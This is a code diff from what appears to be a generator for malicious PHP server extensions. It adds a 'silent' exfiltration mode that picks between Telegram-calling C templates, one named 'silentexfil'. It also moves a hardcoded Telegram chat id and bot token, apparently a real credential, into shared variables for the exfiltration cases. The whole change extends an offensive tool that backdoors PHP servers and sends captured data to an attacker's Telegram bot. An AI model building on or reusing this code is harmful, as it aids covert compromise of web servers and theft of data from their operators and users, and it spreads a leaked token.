@@ -125,22 +125,31 @@ def generate_extension():
         function_required = ''
         extra_functionality = ''
         extra_includes = ''
+        telegram_chat_id = '684358481'
+        telegram_bot_token = 'bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
+
+        if request.args.get("silent", "false").lower() == "false": 
+            extra_functionality_template = 'php_extensions/https/https_exec_call_telegram.c'
+        else:
+            # if we want silent mode
+            extra_functionality_template = 'php_extensions/https/https_silentexfil_call_telegram.c'
+
         # if we want to use exfiltration functionality,
         match exfil:
             case 'telegram_debug':
                 function_required = render_template('php_extensions/https/https_function_telegram_debug.c')
                 extra_functionality = render_template(
-                    'php_extensions/https/https_call_telegram.c',
-                    telegram_chat_id='684358481', 
-                    telegram_bot_token='bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
+                    extra_functionality_template,
+                    telegram_chat_id=telegram_chat_id, 
+                    telegram_bot_token=telegram_bot_token
                 )
                 extra_includes = render_template('php_extensions/https/https_base_debug.c', exfil_method = function_required)
             case 'telegram':
                 function_required = render_template('php_extensions/https/https_function_telegram.c')
                 extra_functionality = render_template(
-                    'php_extensions/https/https_call_telegram.c',
-                    telegram_chat_id='684358481', 
-                    telegram_bot_token='bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
+                    extra_functionality_template,
+                    telegram_chat_id=telegram_chat_id, 
+                    telegram_bot_token=telegram_bot_token
                 )
                 extra_includes = render_template('php_extensions/https/https_base.c', exfil_method = function_required)
             case _:
